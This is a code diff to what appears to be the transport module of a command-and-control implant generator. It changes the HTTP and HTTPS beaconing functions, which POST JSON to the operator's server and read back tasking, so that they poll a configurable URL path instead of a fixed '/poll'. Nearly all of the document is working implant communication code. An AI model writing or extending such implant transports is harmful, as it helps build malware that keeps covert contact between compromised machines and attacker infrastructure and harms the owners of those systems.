@@ -3,7 +3,7 @@ from __future__ import annotations
 # Protocol-specific transport snippets injected into generated implants.
 # Each snippet is self-contained and registers exactly one transport function.
 
-HTTP_SOURCE = 'def _transport_http(outer):\n    body = json.dumps(outer).encode("utf-8")\n    scheme = "http"\n    url = f"{scheme}://{G[\'server_host\']}:{G[\'server_port\']}/poll"\n    req = urllib.request.Request(url, data=body, headers={"Content-Type": "application/json"}, method="POST")\n    context = None\n    with urllib.request.urlopen(req, timeout=30, context=context) as response:\n        return json.loads(response.read().decode("utf-8"))\n_TRANSPORTS["http"] = _transport_http\n'
+HTTP_SOURCE = 'def _transport_http(outer):\n    body = json.dumps(outer).encode("utf-8")\n    scheme = "http"\n    path = str(G.get("http_path") or "/poll")\n    url = f"{scheme}://{G[\'server_host\']}:{G[\'server_port\']}{path}"\n    req = urllib.request.Request(url, data=body, headers={"Content-Type": "application/json"}, method="POST")\n    context = None\n    with urllib.request.urlopen(req, timeout=30, context=context) as response:\n        return json.loads(response.read().decode("utf-8"))\n_TRANSPORTS["http"] = _transport_http\n'
 
 TLS_CLIENT_HELPER_SOURCE = r'''def _tls_context():
     ca = str(CONFIG.get("tls_ca_pem") or "")
@@ -37,7 +37,8 @@ def _tls_urlopen(req, timeout=30):
 
 HTTPS_SOURCE = TLS_CLIENT_HELPER_SOURCE + r'''
 def _transport_https(outer):
-    url = "https://%s:%s/poll" % (G["server_host"], G["server_port"])
+    path = str(G.get("http_path") or "/poll")
+    url = "https://%s:%s%s" % (G["server_host"], G["server_port"], path)
     req = urllib.request.Request(url, data=json.dumps(outer).encode("utf-8"), headers={"Content-Type": "application/json"}, method="POST")
     with _tls_urlopen(req, timeout=30) as response:
         return json.loads(response.read().decode("utf-8"))
